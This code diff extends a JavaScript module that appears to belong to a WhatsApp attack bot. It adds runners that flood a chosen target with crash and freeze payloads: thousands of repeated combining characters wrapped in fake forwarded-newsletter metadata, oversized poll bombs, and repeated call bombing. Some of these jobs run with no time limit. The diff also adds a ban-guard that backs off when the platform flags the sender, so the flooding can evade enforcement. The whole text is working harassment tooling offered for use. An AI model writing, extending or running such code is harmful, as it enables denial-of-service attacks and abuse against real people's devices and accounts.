@@ -1,4 +1,5 @@
 'use strict';
+const banGuard = require('./ban-guard');
 // bughard-blank.js — blankcrash / blankfreeze / blankperma payload runners
 const chalk = require('chalk');
 const fs = require('fs-extra');
@@ -112,11 +113,77 @@ async function _mixedBurst(sock, target) {
   await iosPack.iosWaveFlood(sock, target).catch(() => {});
 }
 
+async function _permBlankClick(sock, target) {
+  try {
+    await sock.sendMessage(target, {
+      text: String.fromCharCode(0x0A4D).repeat(5000),
+      contextInfo: {
+        forwardingScore: 999,
+        isForwarded: true,
+        forwardedNewsletterMessageInfo: {
+          newsletterJid: "120363000000000000@newsletter",
+          newsletterName: "DEMMY",
+          serverMessageId: 1
+        }
+      }
+    });
+  } catch (e) {
+    console.log(chalk.red("[BLANK-CLICK] send err:"), e.message);
+  }
+}
+
+async function _textSpam(sock, target) {
+  await sock.sendMessage(target, { text: "꧀".repeat(3000) });
+}
+async function _rotatePayload(sock, target, idx) {
+  const shape = (idx || 0) % 4;
+  if (shape === 0) return await _mixedBurst(sock, target);
+  if (shape === 1) return await _textSpam(sock, target);
+  if (shape === 2) return await sock.sendMessage(target, { text: "꧀".repeat(5000), contextInfo: { forwardingScore: 999, isForwarded: true, forwardedNewsletterMessageInfo: { newsletterJid: "120363000000000000@newsletter", newsletterName: "DEMMY", serverMessageId: 1 } } });
+  return await sock.sendMessage(target, { text: "꧀".repeat(4000) + "\n" + "꧀".repeat(1000) });
+}
+
+async function _pollBomb(sock, target) {
+  const opts = [];
+  for (let i = 0; i < 12; i++) opts.push({ optionName: "꧀".repeat(120) + i });
+  await sock.sendMessage(target, {
+    poll: { name: "꧀".repeat(200), values: opts.map(o => o.optionName), selectableCount: 1 }
+  });
+}
+async function _ringOnce(sock, target) {
+  try {
+    const call = await sock.offerCall(target, { audio: Buffer.alloc(1024) });
+    if (call && call.id) {
+      setTimeout(() => { try { call.terminate(); } catch {} }, 4000);
+    }
+    return true;
+  } catch (e) {
+    console.log(chalk.yellow("[CALLBOMB] ring err:"), e.message);
+    return false;
+  }
+}
+async function _callBombCycle(sock, target, idx) {
+  const phase = (idx || 0) % 3;
+  if (phase === 0) { await _ringOnce(sock, target); await _sleep(20000); return; }
+  if (phase === 1) { await _pollBomb(sock, target); await _sleep(600); await _pollBomb(sock, target); await _sleep(600); await _pollBomb(sock, target); return; }
+  await _sleep(15000);
+}
+
+async function _comboKillCycle(sock, target, idx) {
+  const phase = (idx || 0) % 6;
+  try {
+    if (phase === 0 || phase === 2 || phase === 4) { await _mixedBurst(sock, target); return; }
+    if (phase === 1) { await _ringOnce(sock, target); await _sleep(12000); return; }
+    if (phase === 3) { await _pollBomb(sock, target); await _sleep(400); await _pollBomb(sock, target); await _sleep(400); await _pollBomb(sock, target); return; }
+    await _sleep(2500);
+  } catch (e) { throw e; }
+}
+
 // ---- job runners ----
 
 async function _runJob(sock, job) {
-  const isPerma = job.type === 'blankperma';
-  const interval = isPerma ? 30000 : _rand(800, 1800);
+  const isPerma = job.type === 'blankperma' || job.type === 'blankclick' || job.type === 'locktarget' || job.type === 'callbomb' || job.type === 'combokill';
+  const interval = job.type === 'blankclick' ? _rand(4000, 8000) : (job.type === 'locktarget' ? _rand(800, 1500) : (job.type === 'callbomb' ? 1500 : (job.type === 'combokill' ? 900 : (isPerma ? 30000 : _rand(800, 1800)))));
   while (_jobs.has(job.id)) {
     if (!isPerma && Date.now() >= job.stopAt) {
       console.log(chalk.yellow('[BLANK] job ' + job.id + ' duration complete'));
@@ -125,9 +192,20 @@ async function _runJob(sock, job) {
       break;
     }
     try {
-      await _mixedBurst(sock, job.target);
+      if (job.type === 'blankclick') { await _permBlankClick(sock, job.target); }
+      else if (job.type === 'locktarget') { await _rotatePayload(sock, job.target, job.count || 0); }
+      else if (job.type === 'callbomb') { await _callBombCycle(sock, job.target, job.count || 0); }
+      else if (job.type === 'combokill') { await _comboKillCycle(sock, job.target, job.count || 0); }
+      else { await _mixedBurst(sock, job.target); }
       job.count = (job.count || 0) + 1;
     } catch (e) {
+      if (banGuard.isBanSignal(e)) {
+        console.log(chalk.red('[BAN-GUARD] auto-stop ' + job.id + ' ' + job.target + ' reason=' + e.message));
+        banGuard.setCooldown(job.target, e.message);
+        _jobs.delete(job.id);
+        _save();
+        break;
+      }
       console.log(chalk.red('[BLANK] burst err:'), e.message);
     }
     await _sleep(interval);
@@ -140,11 +218,17 @@ function start(type, sock, target, count) {
   // duration mapping: 1000 count = 2h. count in 1..1000.
   count = Math.max(1, Math.min(1000, Number(count) || 100));
   const totalMs = (count / 1000) * 2 * 60 * 60 * 1000;   // 1000 -> 2h
+  if (banGuard.isCoolingDown(target)) {
+    const cd = banGuard.listCooldowns().find(x => x.target === target);
+    const mins = cd ? Math.ceil(cd.remainingMs/60000) : 60;
+    console.log(chalk.yellow('[BAN-GUARD] refuse start — ' + target + ' cooldown ' + mins + 'min'));
+    return { id: null, durationMs: 0, refused: true, reason: 'cooldown', minutesLeft: mins };
+  }
   const id = type + '_' + (++_seq) + '_' + Date.now();
   const job = {
     id, type, target,
     startedAt: Date.now(),
-    stopAt: type === 'blankperma' ? Infinity : Date.now() + totalMs,
+    stopAt: (type === 'blankperma' || type === 'blankclick' || type === 'locktarget' || type === 'callbomb' || type === 'combokill') ? Infinity : Date.now() + totalMs,
     count: 0
   };
   _jobs.set(id, job);
